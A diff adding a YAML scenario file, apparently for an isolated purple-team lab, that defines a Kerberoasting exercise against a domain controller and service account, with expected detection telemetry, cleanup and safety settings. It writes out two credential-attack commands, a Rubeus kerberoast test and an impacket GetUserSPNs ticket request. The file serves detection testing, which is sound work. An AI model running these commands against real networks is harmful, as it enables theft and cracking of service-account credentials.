@@ -1,0 +1,16 @@
+id: kerberoasting
+name: "Kerberoasting"
+mitre_techniques: [T1558.003]
+target: "dc01 10.10.30.5 / svc-sql"
+prerequisites: {attack_tier: high, detect_tier: basic}
+steps:
+  - {type: atomic, ref: "T1558.003", command: "Invoke-AtomicTest T1558.003 -TestNumbers 1 (Rubeus kerberoast)"}
+  - {type: manual, ref: "impacket", command: "GetUserSPNs.py corp.local/jdoe -dc-ip 10.10.30.5 -request"}
+expected_telemetry:
+  - "Wazuh 60106/100002 placeholder: Kerberos TGS RC4 (4769, enc 0x17)"
+  - "Sysmon EID 1 Rubeus/GetUserSPNs"
+  - "Zeek kerberos.log TGS requests"
+cleanup:
+  - "Remove artifacts/implants created; rotate lab creds if dumped"
+  - "labctl reset --node <target> if state polluted"
+safety: "Isolated lab only. Runner dry-run by default; --execute requires LAB_CONFIRM=1."
